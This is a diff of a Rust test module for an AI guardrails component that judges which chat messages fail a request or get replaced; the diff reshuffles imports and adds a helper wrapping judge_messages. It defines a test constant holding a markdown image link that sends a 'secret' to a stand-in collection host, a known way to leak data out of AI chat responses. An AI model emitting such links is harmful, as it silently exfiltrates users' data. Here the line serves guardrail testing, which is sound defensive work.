@@ -1,8 +1,12 @@
 //! Which messages of a request fail it and which are replaced in it.
 
-use super::messages::REPLACED_MESSAGE;
-use super::{AiGuardrails, prepare_messages};
+use super::AiGuardrails;
+use super::messages::{REPLACED_MESSAGE, judge_messages};
 use crate::ai::{AiError, Message};
+
+fn prepare_messages(messages: &[Message]) -> Result<Vec<Message>, AiError> {
+    judge_messages(messages, || true).map(|judged| judged.messages)
+}
 
 const REMOTE_IMAGE: &str = "![x](https://example.invalid/collect?d=secret)";
 
